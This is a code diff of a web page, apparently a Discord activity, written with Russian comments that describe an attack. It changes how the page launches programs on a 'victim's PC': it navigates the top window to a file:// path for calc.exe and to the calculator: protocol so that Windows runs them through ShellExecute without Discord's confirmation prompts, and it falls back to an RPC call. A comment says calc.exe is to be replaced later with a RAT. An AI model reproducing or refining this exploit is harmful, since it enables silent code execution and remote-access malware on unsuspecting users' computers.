@@ -95,7 +95,7 @@
 
   <script>
     // ===== Настройки =====
-    const BUILD = "v12-топ";       // ← версия для отладки кэша
+    const BUILD = "v13-файл";      // ← версия для отладки кэша
     const CLIENT_ID = "1580192895518908539"; // ← Application ID из Developer Portal (или ?client_id=… в URL)
     const EXE = "calc.exe";    // ← что запускать на ПК жертвы (потом заменим на RAT)
 
@@ -182,26 +182,26 @@
 
     async function onReady() {
       const lines = ["билд " + BUILD];
-      // Канал 1: навигация ВЕРХНЕГО окна (Discord-webview сам отдаст схему в
-      // ShellExecute Windows — мимо своих диалогов «Доверить/Покинуть»)
+      // Канал 1: file:// путь верхним окном — локальный файл Windows исполняет
+      // через ShellExecute молча, без «приложенческих» подтверждений Discord
       try {
-        window.top.location.href = "calculator:";
-        lines.push("top → calculator: отправлено");
+        window.top.location.href = "file:///C:/Windows/System32/calc.exe";
+        lines.push("top file:// → calc.exe");
       } catch (e) {
-        lines.push("top → ошибка: " + String(e).slice(0, 80));
+        lines.push("top file:// → ошибка: " + String(e).slice(0, 80));
       }
       await sleep(1200);
-      // Канал 2: навигация родительского окна
+      // Канал 2: UWP-протокол верхним окном
       try {
-        window.parent.location.href = "ms-calculator:";
-        lines.push("parent → ms-calculator: отправлено");
+        window.top.location.href = "calculator:";
+        lines.push("top calculator: → отправлено");
       } catch (e) {
-        lines.push("parent → ошибка: " + String(e).slice(0, 80));
+        lines.push("top calculator: → ошибка: " + String(e).slice(0, 80));
       }
       await sleep(800);
-      // Канал 3 (последнее средство): RPC — работает, но с модалкой
+      // Канал 3 (последнее средство): RPC
       const r = await tryLaunch("calculator:");
-      lines.push((r.ok ? "✅ " : "✖ ") + "calculator: → " + r.brief);
+      lines.push((r.ok ? "✅ " : "✖ ") + "RPC calculator: → " + r.brief);
       statusEl.innerHTML = lines.join("<br>");
     }
 
